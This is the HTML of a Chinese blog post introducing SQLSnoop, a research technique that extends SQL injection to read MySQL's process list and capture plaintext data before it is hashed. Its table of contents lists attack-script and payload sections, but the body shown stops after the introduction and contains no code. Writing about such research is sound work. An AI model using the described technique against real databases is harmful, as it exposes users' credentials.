@@ -1,0 +1,1309 @@
+  <!DOCTYPE html>
+  <html lang="zh-CN"  
+      data-theme-mode="auto"
+  >
+  <head>
+  <meta charset="utf-8">
+  
+  
+  
+  <script>window.REIMU_CONFIG = {};window.REIMU_CONFIG.icon_font = '4552607_a0oqhord1y';window.REIMU_CONFIG.clipboard_tips = {"success":{"zh-CN":"复制成功 (*^▽^*)"},"fail":{"zh-CN":"复制失败 (ﾟ⊿ﾟ)ﾂ"},"copyright":{"enable":false,"count":50,"license_type":"by-nc-sa"}};window.REIMU_CONFIG.clipboard_tips.copyright.content = '本博客所有文章除特别声明外，均采用 BY-NC-SA 许可协议。转载请注明出处！';window.REIMU_CONFIG.code_block = {"expand":true};window.REIMU_CONFIG.base = 'https://suc2es2.github.io';</script>
+  <title>
+    SQLSnoop 技术探究 | 雾島风起時
+  </title>
+  <meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin><link rel="preload" as="style" href="https://fonts.googleapis.com/css?family=Mulish:400,400italic,700,700italic|Noto Serif SC:400,400italic,700,700italic&display=swap"><link rel="stylesheet" href="https://fonts.googleapis.com/css?family=Mulish:400,400italic,700,700italic|Noto Serif SC:400,400italic,700,700italic&display=swap" media="print" onload="this.media='all'">
+    <link rel="preload" href="//at.alicdn.com/t/c/font_4552607_a0oqhord1y.woff2" as="font" type="font/woff2" crossorigin="anonymous">
+    
+<link rel="stylesheet" href="/css/loader.css">
+
+    <meta name="description" content="SQLSnoop 技术探究SQLSnoop 是一种基于 SQL 注入（SQL Injection）的扩展攻击技术，由 Dowon Jeong 等研究人员于 2026 年在论文《SQLSnoop: Secondary DBMS Attack by Expanding SQL Injection Techniques》中提出 与传统 SQL 注入主要关注数据库中存储的数据不同，SQLSnoop 将攻击">
+<meta property="og:type" content="article">
+<meta property="og:title" content="SQLSnoop 技术探究">
+<meta property="og:url" content="https://suc2es2.github.io/2015/04/14/SQLSnoop%20%E6%94%BB%E5%87%BB%E6%B7%B1%E5%85%A5%E7%A0%94%E7%A9%B6/index.html">
+<meta property="og:site_name" content="雾島风起時">
+<meta property="og:description" content="SQLSnoop 技术探究SQLSnoop 是一种基于 SQL 注入（SQL Injection）的扩展攻击技术，由 Dowon Jeong 等研究人员于 2026 年在论文《SQLSnoop: Secondary DBMS Attack by Expanding SQL Injection Techniques》中提出 与传统 SQL 注入主要关注数据库中存储的数据不同，SQLSnoop 将攻击">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://pic1.imgdb.cn/i/035Jlaf7t40rHCkdC2Nfqc.png">
+<meta property="og:image" content="https://pic1.imgdb.cn/i/035JliOkBykWV43TMBXR6n.png">
+<meta property="og:image" content="https://pic1.imgdb.cn/i/035Jm0UtIn5AiOAftMh9BM.png">
+<meta property="og:image" content="https://pic1.imgdb.cn/i/035Jm3yPCEvjlj1TD7losm.png">
+<meta property="og:image" content="https://pic1.imgdb.cn/i/035JmGeuXsgMqw06xs5eTu.png">
+<meta property="og:image" content="https://pic1.imgdb.cn/i/035JmPXtflWs4l3w2b9yXb.png">
+<meta property="og:image" content="https://pic1.imgdb.cn/i/035JmXLPF9cz7yHBOIgoGo.png">
+<meta property="og:image" content="https://pic1.imgdb.cn/i/035JnMBxyC1adVVnTh34ne.png">
+<meta property="og:image" content="https://pic1.imgdb.cn/i/035JnOxluYyhBkwl9VwoyF.png">
+<meta property="og:image" content="https://pic1.imgdb.cn/i/035Jnha9x33Sk7wryQpgjR.png">
+<meta property="og:image" content="https://pic1.imgdb.cn/i/035Jo6NHZhVu48LRDBEu3T.png">
+<meta property="og:image" content="https://pic1.imgdb.cn/i/035Jo7FWdWmOQVC9XSEz1e.png">
+<meta property="og:image" content="https://pic1.imgdb.cn/i/035JoGROVBB80HdwPvnqWc.png">
+<meta property="og:image" content="https://pic1.imgdb.cn/i/035JoGr1oiOkewCp2AjLo1.png">
+<meta property="og:image" content="https://pic1.imgdb.cn/i/035JoJITCC7jKXWTpltj0x.png">
+<meta property="og:image" content="https://pic1.imgdb.cn/i/035JoLAAf2oET1Kire4Qbm.png">
+<meta property="og:image" content="https://pic1.imgdb.cn/i/035JoQiyXE6TwvBiPzHgHT.png">
+<meta property="og:image" content="https://pic1.imgdb.cn/i/035JoScDQtulJpIz87dl8i.png">
+<meta property="og:image" content="https://pic1.imgdb.cn/i/035Joq22kz6lFyGC6547Ej.png">
+<meta property="og:image" content="https://pic1.imgdb.cn/i/035JorRuR6OTkQk95YDptV.png">
+<meta property="og:image" content="https://pic1.imgdb.cn/i/035JosJ42gNmUFws4KH0jo.png">
+<meta property="og:image" content="https://pic1.imgdb.cn/i/035JovnwXl5Gg9n2Tb3WTK.png">
+<meta property="og:image" content="https://pic1.imgdb.cn/i/035Jp3bRp3NGpIbgHbIf6M.png">
+<meta property="og:image" content="https://pic1.imgdb.cn/i/035Jp3FaGH0rQQD9qydse7.png">
+<meta property="og:image" content="https://pic1.imgdb.cn/i/035Jp5d0CFdRGvXbeC9S6R.png">
+<meta property="og:image" content="https://pic1.imgdb.cn/i/035Jst6vh94jDMnKjtDLcR.png">
+<meta property="og:image" content="https://pic1.imgdb.cn/i/035JsubCPnKjkHIfcxmkif.png">
+<meta property="og:image" content="https://pic1.imgdb.cn/i/035Jtt9uYwXuJ9bI9V1Kv5.png">
+<meta property="article:published_time" content="2015-04-14T05:18:00.000Z">
+<meta property="article:modified_time" content="2026-12-23T22:18:42.786Z">
+<meta property="article:author" content="ALL">
+<meta property="article:tag" content="SQLSnoop">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://pic1.imgdb.cn/i/035Jlaf7t40rHCkdC2Nfqc.png">
+    <link rel="alternate" href="/atom.xml" title="雾島风起時" type="application/atom+xml">
+    <link rel="shortcut icon" href="/images/favicon.ico">
+  
+<link rel="stylesheet" href="/css/style.css">
+
+  <link rel="preload" as="style" onload="this.onload=null;this.rel='stylesheet'" href="https://npm.webcache.cn/photoswipe@5.4.4/dist/photoswipe.css" integrity="sha384-IfxC36XL/toUyJ939C73PcgMuRzAZuIzZxE38drsmO5p6jD7ei+Zx/1oA/0l8ysE" crossorigin="anonymous">
+    
+<script src="https://npm.webcache.cn/pace-js@1.2.4/pace.min.js" integrity="sha384-k6YtvFUEIuEFBdrLKJ3YAUbBki333tj1CSUisai5Cswsg9wcLNaPzsTHDswp4Az8" crossorigin="anonymous"></script>
+
+    
+<link rel="stylesheet" href="https://npm.webcache.cn/@reimujs/aos@0.1.2/dist/aos.css" integrity="sha384-GMRP93c6Hkz9JVKGAuRR3nTS7M07RwPgTFenXiosjq2VbVgvdDNcz1g6Mkj8AONa" crossorigin="anonymous">
+
+<meta name="generator" content="Hexo 8.1.1"></head>
+
+  <body>
+      <div id='loader'>
+    <div class="loading-left-bg loading-bg"></div>
+    <div class="loading-right-bg loading-bg"></div>
+    <div class="spinner-box">
+      <div class="loading-taichi rotate">
+          <svg width="150" height="150" viewBox="0 0 1024 1024" class="icon" version="1.1" xmlns="https://www.w3.org/2000/svg" shape-rendering="geometricPrecision">
+            <path d="M303.5 432A80 80 0 0 1 291.5 592A80 80 0 0 1 303.5 432z" fill="var(--red-1, #ff5252)" />
+            <path d="M512 65A447 447 0 0 1 512 959L512 929A417 417 0 0 0 512 95A417 417 0 0 0 512 929L512 959A447 447 0 0 1 512 65z 
+           M512 95A417 417 0 0 1 929 512A208.5 208.5 0 0 1 720.5 720.5L720.5 592A80 80 0 0 0 720.5 432A80 80 0 0 0 720.5 592L720.5 720.5A208.5 208.5 0 0 1 512 512A208.5 208.5 0 0 0 303.5 303.5A208.5 208.5 0 0 0 95 512A417 417 0 0 1 512 95z" fill="var(--red-1, #ff5252)" />
+          </svg>
+      </div>
+      <div class="loading-word">少女祈祷中...</div>
+    </div>
+  </div>
+  <script>
+    var time = null;
+    var loaderEl = document.getElementById('loader');
+    var startLoading = () => {
+      time = Date.now();
+      loaderEl.classList.remove("loading");
+    }
+    var hideLoader = () => {
+      document.body.style.overflow = 'auto';
+      loader.classList.add('loading');
+    };
+
+    var endLoading = () => {
+      if (!time) {
+        hideLoader();
+      } else {
+        if (Date.now() - time > 500) {
+          time = null;
+          hideLoader();
+        } else {
+          setTimeout(endLoading, 500 - (Date.now() - time));
+          time = null;
+        }
+      }
+    }
+    window.addEventListener('DOMContentLoaded', endLoading);
+    loaderEl.addEventListener('click', endLoading);
+  </script>
+<div id="copy-tooltip"></div>
+<div id="heatmap-tooltip"></div>
+
+
+    <div id="container">
+      <div id="wrap">
+        <div id="header-nav">
+  <nav id="main-nav" aria-label="Primary navigation">
+        <a class="main-nav-link-wrap" href="/">
+            <div class="main-nav-icon icon rotate">
+                &#xe62b;
+            </div>
+          <span class="main-nav-link">首页</span>
+        </a>
+        <a class="main-nav-link-wrap" href="/archives">
+            <div class="main-nav-icon icon rotate">
+                &#xe62b;
+            </div>
+          <span class="main-nav-link">归档</span>
+        </a>
+        <a class="main-nav-link-wrap" href="/about">
+            <div class="main-nav-icon icon rotate">
+                &#xe62b;
+            </div>
+          <span class="main-nav-link">关于</span>
+        </a>
+        <a class="main-nav-link-wrap" href="/friend">
+            <div class="main-nav-icon icon rotate">
+                &#xe62b;
+            </div>
+          <span class="main-nav-link">友链</span>
+        </a>
+    <a id="main-nav-toggle" class="nav-icon" aria-label="Toggle navigation" role="button"></a>
+  </nav>
+  <nav id="sub-nav" aria-label="Secondary navigation">
+      <a id="nav-rss-link" class="nav-icon" href="/atom.xml" title="RSS 订阅" aria-label="RSS 订阅" target="_blank"></a>
+  </nav>
+</div>
+<header id="header" aria-label="Site header">
+        <picture>
+        </picture>
+          <img  fetchpriority="high" src="/images/banner.webp" alt="SQLSnoop 技术探究">
+  <div id="header-outer">
+    <div id="header-title">
+          <span id="logo">
+            <h1 data-aos="slide-up">SQLSnoop 技术探究</h1>
+          </span>
+        <h2 id="subtitle-wrap" data-aos="slide-down">
+        </h2>
+    </div>
+  </div>
+</header>
+
+        <div id="content" aria-label="Page content"  class="sidebar-right" >
+          <aside id="sidebar" aria-label="Sidebar">
+  <div class="sidebar-wrapper-container sticky">
+  <div class="sidebar-wrapper">
+    <div class="sidebar-wrap" data-aos="fade-up">
+          <div class="sidebar-toc-sidebar"><h3 class="toc-title">文章目录</h3>
+<div class="sidebar-toc-wrapper toc-div-class" >
+    <ol class="toc"><li class="toc-item toc-level-1"><a class="toc-link" href="#SQLSnoop-%E6%8A%80%E6%9C%AF%E6%8E%A2%E7%A9%B6"><span class="toc-number">1.</span> <span class="toc-text">SQLSnoop 技术探究</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#MySQL-Process-List-%E6%9C%BA%E5%88%B6"><span class="toc-number">1.1.</span> <span class="toc-text">MySQL Process List 机制</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E8%AE%A4%E8%AF%86-Process-List"><span class="toc-number">1.1.1.</span> <span class="toc-text">认识 Process List</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E9%AA%8C%E8%AF%81%E8%BF%9E%E6%8E%A5%E4%B8%8E%E8%BF%90%E8%A1%8C%E6%97%B6%E4%BF%A1%E6%81%AF%E7%9A%84%E5%85%B3%E7%B3%BB"><span class="toc-number">1.1.2.</span> <span class="toc-text">验证连接与运行时信息的关系</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%AE%9E%E9%AA%8C%E7%BB%93%E8%AE%BA"><span class="toc-number">1.1.3.</span> <span class="toc-text">实验结论</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Process-List-%E7%9A%84%E7%94%9F%E5%91%BD%E5%91%A8%E6%9C%9F"><span class="toc-number">1.2.</span> <span class="toc-text">Process List 的生命周期</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%B8%A4%E6%AC%A1%E5%AE%9E%E9%AA%8C%E5%AF%B9%E6%AF%94"><span class="toc-number">1.2.1.</span> <span class="toc-text">两次实验对比</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E7%9E%AC%E6%80%81%E4%BF%A1%E6%81%AF"><span class="toc-number">1.2.2.</span> <span class="toc-text">瞬态信息</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%AE%9E%E9%AA%8C%E7%BB%93%E8%AE%BA-1"><span class="toc-number">1.2.3.</span> <span class="toc-text">实验结论</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#MySQL-5-7-26-PROCESSLIST-%E6%BA%90%E7%A0%81%E5%88%86%E6%9E%90"><span class="toc-number">1.3.</span> <span class="toc-text">MySQL 5.7.26 PROCESSLIST 源码分析</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E7%B3%BB%E7%BB%9F%E8%A1%A8%E6%B3%A8%E5%86%8C%E6%9C%BA%E5%88%B6"><span class="toc-number">1.3.1.</span> <span class="toc-text">系统表注册机制</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%A0%B8%E5%BF%83%E6%95%B0%E6%8D%AE%E7%94%9F%E6%88%90"><span class="toc-number">1.3.2.</span> <span class="toc-text">核心数据生成</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Fill-process-list-%E7%B1%BB%E7%9A%84%E7%BB%93%E6%9E%84"><span class="toc-number">1.3.3.</span> <span class="toc-text">Fill_process_list 类的结构</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E8%AE%BF%E9%97%AE%E6%9D%83%E9%99%90%E5%88%A4%E6%96%AD%E6%9C%BA%E5%88%B6"><span class="toc-number">1.3.4.</span> <span class="toc-text">访问权限判断机制</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#%E8%8E%B7%E5%8F%96%E5%AE%89%E5%85%A8%E4%B8%8A%E4%B8%8B%E6%96%87"><span class="toc-number">1.3.4.1.</span> <span class="toc-text">获取安全上下文</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E6%A3%80%E6%9F%A5-PROCESS-%E6%9D%83%E9%99%90"><span class="toc-number">1.3.4.2.</span> <span class="toc-text">检查 PROCESS 权限</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E4%BC%9A%E8%AF%9D%E8%AE%B0%E5%BD%95%E8%BF%87%E6%BB%A4"><span class="toc-number">1.3.4.3.</span> <span class="toc-text">会话记录过滤</span></a></li></ol></li><li class="toc-item toc-level-3"><a class="toc-link" href="#PROCESSLIST-%E5%AD%97%E6%AE%B5%E5%A6%82%E4%BD%95%E7%94%9F%E6%88%90"><span class="toc-number">1.3.5.</span> <span class="toc-text">PROCESSLIST 字段如何生成</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#INFO-%E5%AD%97%E6%AE%B5"><span class="toc-number">1.3.5.1.</span> <span class="toc-text">INFO 字段</span></a></li></ol></li><li class="toc-item toc-level-3"><a class="toc-link" href="#SQL-%E6%96%87%E6%9C%AC%E8%AF%BB%E5%8F%96%E6%9C%BA%E5%88%B6%EF%BC%9ATHD-query"><span class="toc-number">1.3.6.</span> <span class="toc-text">SQL 文本读取机制：THD::query()</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#SQL-%E6%96%87%E6%9C%AC%E5%86%99%E5%85%A5%E6%9C%BA%E5%88%B6%EF%BC%9ATHD-set-query"><span class="toc-number">1.3.7.</span> <span class="toc-text">SQL 文本写入机制：THD::set_query()</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Performance-Schema-%E7%9B%B8%E5%85%B3%E6%9C%BA%E5%88%B6"><span class="toc-number">1.3.8.</span> <span class="toc-text">Performance Schema 相关机制</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#SQL-%E6%96%87%E6%9C%AC%E9%87%8D%E7%BD%AE%E6%9C%BA%E5%88%B6"><span class="toc-number">1.3.9.</span> <span class="toc-text">SQL 文本重置机制</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#SQL-%E6%96%87%E6%9C%AC%E7%9A%84%E8%AE%BE%E7%BD%AE%E8%BF%87%E7%A8%8B"><span class="toc-number">1.3.10.</span> <span class="toc-text">SQL 文本的设置过程</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#SQL-%E6%96%87%E6%9C%AC%E7%9A%84%E6%B8%85%E7%90%86%E8%BF%87%E7%A8%8B"><span class="toc-number">1.3.11.</span> <span class="toc-text">SQL 文本的清理过程</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#SQL-%E6%96%87%E6%9C%AC%E7%94%9F%E5%91%BD%E5%91%A8%E6%9C%9F"><span class="toc-number">1.3.12.</span> <span class="toc-text">SQL 文本生命周期</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#SQLSnoop-%E6%A6%82%E5%BF%B5%E9%AA%8C%E8%AF%81%E5%AE%9E%E9%AA%8C"><span class="toc-number">1.4.</span> <span class="toc-text">SQLSnoop 概念验证实验</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%88%9B%E5%BB%BA%E5%AE%9E%E9%AA%8C%E6%95%B0%E6%8D%AE%E8%A1%A8"><span class="toc-number">1.4.1.</span> <span class="toc-text">创建实验数据表</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%9C%80%E5%B0%8F%E5%8C%96%E9%AA%8C%E8%AF%81"><span class="toc-number">1.4.2.</span> <span class="toc-text">最小化验证</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E4%B8%8D%E5%90%8C%E6%95%B0%E6%8D%AE%E5%BA%93%E8%B4%A6%E6%88%B7%E7%9A%84%E4%BC%9A%E8%AF%9D%E9%9A%94%E7%A6%BB%E5%AE%9E%E9%AA%8C"><span class="toc-number">1.5.</span> <span class="toc-text">不同数据库账户的会话隔离实验</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%88%9B%E5%BB%BA%E4%B8%A4%E4%B8%AA%E7%8B%AC%E7%AB%8B%E5%AE%9E%E9%AA%8C%E8%B4%A6%E6%88%B7"><span class="toc-number">1.5.1.</span> <span class="toc-text">创建两个独立实验账户</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%89%93%E5%BC%80%E7%BB%88%E7%AB%AF-A"><span class="toc-number">1.5.2.</span> <span class="toc-text">打开终端 A</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%89%93%E5%BC%80%E7%BB%88%E7%AB%AF-B"><span class="toc-number">1.5.3.</span> <span class="toc-text">打开终端 B</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#PROCESS-%E6%9D%83%E9%99%90%E5%AF%B9%E8%BF%90%E8%A1%8C%E6%97%B6%E4%BF%A1%E6%81%AF%E5%8F%AF%E8%A7%81%E6%80%A7%E7%9A%84%E5%BD%B1%E5%93%8D%E5%AE%9E%E9%AA%8C"><span class="toc-number">1.6.</span> <span class="toc-text">PROCESS 权限对运行时信息可见性的影响实验</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%88%9B%E5%BB%BA%E4%B8%93%E7%94%A8%E7%9B%91%E6%8E%A7%E8%B4%A6%E6%88%B7"><span class="toc-number">1.6.1.</span> <span class="toc-text">创建专用监控账户</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%AE%9E%E9%AA%8C%E7%BB%84-A%EF%BC%9A%E6%9C%AA%E6%8E%88%E4%BA%88-PROCESS-%E6%9D%83%E9%99%90"><span class="toc-number">1.6.2.</span> <span class="toc-text">实验组 A：未授予 PROCESS 权限</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%AE%9E%E9%AA%8C%E7%BB%84-B%EF%BC%9A%E6%8E%88%E4%BA%88%E7%9B%91%E6%8E%A7%E6%9D%83%E9%99%90"><span class="toc-number">1.6.3.</span> <span class="toc-text">实验组 B：授予监控权限</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%AE%9E%E9%AA%8C%E7%BB%93%E8%AE%BA-2"><span class="toc-number">1.6.4.</span> <span class="toc-text">实验结论</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%90%AD%E5%BB%BA-PHP-MySQL-%E5%AE%9E%E9%99%85%E4%B8%9A%E5%8A%A1%E5%AE%9E%E9%AA%8C%E7%8E%AF%E5%A2%83"><span class="toc-number">1.7.</span> <span class="toc-text">搭建 PHP + MySQL 实际业务实验环境</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#Web-%E7%94%A8%E6%88%B7%E8%BA%AB%E4%BB%BD%E4%B8%8E%E6%95%B0%E6%8D%AE%E5%BA%93%E8%BF%9E%E6%8E%A5%E8%BA%AB%E4%BB%BD%E6%98%A0%E5%B0%84%E5%AE%9E%E9%AA%8C"><span class="toc-number">1.7.1.</span> <span class="toc-text">Web 用户身份与数据库连接身份映射实验</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#%E5%AE%9E%E9%AA%8C%E7%9B%AE%E6%A0%87"><span class="toc-number">1.7.1.1.</span> <span class="toc-text">实验目标</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E4%BF%AE%E6%94%B9-index-php"><span class="toc-number">1.7.1.2.</span> <span class="toc-text">修改 index.php</span></a><ol class="toc-child"><li class="toc-item toc-level-5"><a class="toc-link" href="#%E5%88%9D%E5%A7%8B%E5%8C%96%E8%AF%8A%E6%96%AD%E5%8F%98%E9%87%8F"><span class="toc-number">1.7.1.2.1.</span> <span class="toc-text">初始化诊断变量</span></a></li><li class="toc-item toc-level-5"><a class="toc-link" href="#%E8%8E%B7%E5%8F%96%E5%BD%93%E5%89%8D%E6%95%B0%E6%8D%AE%E5%BA%93%E8%BF%9E%E6%8E%A5%E4%BF%A1%E6%81%AF"><span class="toc-number">1.7.1.2.2.</span> <span class="toc-text">获取当前数据库连接信息</span></a></li><li class="toc-item toc-level-5"><a class="toc-link" href="#%E6%98%BE%E7%A4%BA%E5%AE%9E%E9%AA%8C%E7%BB%93%E6%9E%9C"><span class="toc-number">1.7.1.2.3.</span> <span class="toc-text">显示实验结果</span></a></li></ol></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E5%88%86%E5%88%AB%E7%99%BB%E5%BD%95%E4%B8%A4%E4%B8%AA-Web-%E7%94%A8%E6%88%B7"><span class="toc-number">1.7.1.3.</span> <span class="toc-text">分别登录两个 Web 用户</span></a></li></ol></li><li class="toc-item toc-level-3"><a class="toc-link" href="#SQL-%E6%B3%A8%E5%85%A5%E8%B7%A8%E4%BC%9A%E8%AF%9D%E6%88%AA%E8%8E%B7%E5%AE%9E%E9%AA%8C"><span class="toc-number">1.7.2.</span> <span class="toc-text">SQL 注入跨会话截获实验</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#%E6%94%BB%E5%87%BB%E8%84%9A%E6%9C%AC"><span class="toc-number">1.7.2.1.</span> <span class="toc-text">攻击脚本</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E5%8F%97%E5%AE%B3%E8%80%85%E4%BE%A7%E8%AE%BE%E8%AE%A1"><span class="toc-number">1.7.2.2.</span> <span class="toc-text">受害者侧设计</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E6%94%BB%E5%87%BB%E8%80%85%E8%BD%AE%E8%AF%A2%E4%BE%A7%E8%AE%BE%E8%AE%A1"><span class="toc-number">1.7.2.3.</span> <span class="toc-text">攻击者轮询侧设计</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E7%BB%9F%E8%AE%A1%E4%BE%A7%E8%AE%BE%E8%AE%A1"><span class="toc-number">1.7.2.4.</span> <span class="toc-text">统计侧设计</span></a></li></ol></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%8D%95%E6%9D%A1%E6%B3%A8%E5%85%A5-SQL-%E5%86%85%E8%BD%AE%E8%AF%A2%E5%BE%AA%E7%8E%AF%E5%AE%9E%E9%AA%8C"><span class="toc-number">1.7.3.</span> <span class="toc-text">单条注入 SQL 内轮询循环实验</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#%E4%B8%BA%E4%BB%80%E4%B9%88%E9%9C%80%E8%A6%81%E5%8D%95%E8%AF%AD%E5%8F%A5%E5%BE%AA%E7%8E%AF"><span class="toc-number">1.7.3.1.</span> <span class="toc-text">为什么需要单语句循环</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#Payload"><span class="toc-number">1.7.3.2.</span> <span class="toc-text">Payload</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E6%94%BB%E5%87%BB%E8%80%85%E6%97%B6%E5%BA%8F%E8%AE%BE%E8%AE%A1"><span class="toc-number">1.7.3.3.</span> <span class="toc-text">攻击者时序设计</span></a></li></ol></li></ol></li></ol></li></ol>
+</div>
+</div>
+          <div class="sidebar-common-sidebar hidden"><div class="sidebar-author">
+  <img data-src="/avatar/avatar.webp" data-sizes="auto" alt="ALL" class="lazyload">
+  <div class="sidebar-author-name">ALL</div>
+  <div class="sidebar-description">雾島风起時の日常</div>
+</div>
+<div class="sidebar-state">
+  <div class="sidebar-state-article">
+    <div>文章</div>
+    <div class="sidebar-state-number">320</div>
+  </div>
+  <div class="sidebar-state-category">
+    <div>分类</div>
+    <div class="sidebar-state-number">24</div>
+  </div>
+  <div class="sidebar-state-tag">
+    <div>标签</div>
+    <div class="sidebar-state-number">211</div>
+  </div>
+</div>
+<div class="sidebar-social" >
+    <div class="icon-github sidebar-social-icon">
+      <a href=https://github.com/duckpigdog itemprop="url" target="_blank" aria-label="github" rel="noopener nofollow noreferrer"></a>
+    </div>
+    <div class="icon-bilibili sidebar-social-icon">
+      <a href=https://space.bilibili.com/1337537884?spm_id_from=333.1007.0.0 itemprop="url" target="_blank" aria-label="bilibili" rel="noopener nofollow noreferrer"></a>
+    </div>
+</div>
+<div class="sidebar-menu">
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/" aria-label="首页"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">首页</div>
+      </div>
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/archives" aria-label="归档"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">归档</div>
+      </div>
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/about" aria-label="关于"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">关于</div>
+      </div>
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/friend" aria-label="友链"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">友链</div>
+      </div>
+</div>
+</div>
+          <div class="sidebar-btn-wrapper" style="position:static">
+            <div class="sidebar-toc-btn current"></div>
+            <div class="sidebar-common-btn"></div>
+          </div>
+    </div>
+  </div>
+  <div class="sidebar-widget">
+  </div>
+  </div>
+</aside>
+
+          <section id="main" aria-label="Main content"><article id="post-SQLSnoop 攻击深入研究" class="h-entry article" itemscope itemtype="https://schema.org/BlogPosting">
+  <div class="article-inner" data-aos="fade-up">
+    <div class="article-meta">
+      <div class="article-date">
+  <span class="article-date-link icon-calendar" data-aos="zoom-in">
+    <time datetime="2015-04-14T05:18:00.000Z" itemprop="datePublished">2015-04-14</time>
+    <time style="display: none;" id="post-update-time">2026-12-24</time>
+  </span>
+</div>
+
+    </div>
+    
+    <div class="hr-line"></div>
+    
+    <div class="e-content article-entry" itemprop="articleBody">
+        <h1 id="SQLSnoop-技术探究"><a href="#SQLSnoop-技术探究" class="headerlink" title="SQLSnoop 技术探究"></a>SQLSnoop 技术探究</h1><p>SQLSnoop 是一种基于 SQL 注入（SQL Injection）的扩展攻击技术，由 Dowon Jeong 等研究人员于 2026 年在论文《SQLSnoop: Secondary DBMS Attack by Expanding SQL Injection Techniques》中提出</p>
+<p>与传统 SQL 注入主要关注数据库中存储的数据不同，SQLSnoop 将攻击面扩展至数据库管理系统的运行时监控机制，研究 SQL 语句在执行过程中产生的瞬态信息泄露问题</p>
+<p>其核心原理在于，即使敏感数据经过数据库内置哈希函数处理后才被持久化存储，原始数据仍可能在处理过程中暴露于数据库的运行时监控信息中。因此，SQLSnoop 无须破解哈希算法，即可威胁数据在处理阶段的保密性</p>
+<p>原论文在 MySQL、Microsoft SQL Server、Oracle 和 PostgreSQL 四种关系型数据库中进行了概念验证，并以 MySQL 为主要对象开展定量实验</p>
+<p>SQLSnoop 的研究价值在于揭示了传统 SQL 注入之外的数据库运行时攻击面，为数据库安全、敏感信息保护及访问控制机制研究提供了新的视角</p>
+<p><strong>参考论文：</strong> <a target="_blank" rel="noopener" href="https://doi.org/10.3390/app16125937?utm_source=chatgpt.com">SQLSnoop: Secondary DBMS Attack by Expanding SQL Injection Techniques</a></p>
+<h2 id="MySQL-Process-List-机制"><a href="#MySQL-Process-List-机制" class="headerlink" title="MySQL Process List 机制"></a>MySQL Process List 机制</h2><p>本次实验需要弄清楚四个问题：</p>
+<ul>
+<li><p>Process List 是什么？</p>
+</li>
+<li><p>Process List 中存储了哪些信息？</p>
+</li>
+<li><p>数据库连接与 Process List 记录之间有什么关系？</p>
+</li>
+<li><p>MySQL 为什么能够记录当前正在执行的 SQL 语句？</p>
+</li>
+</ul>
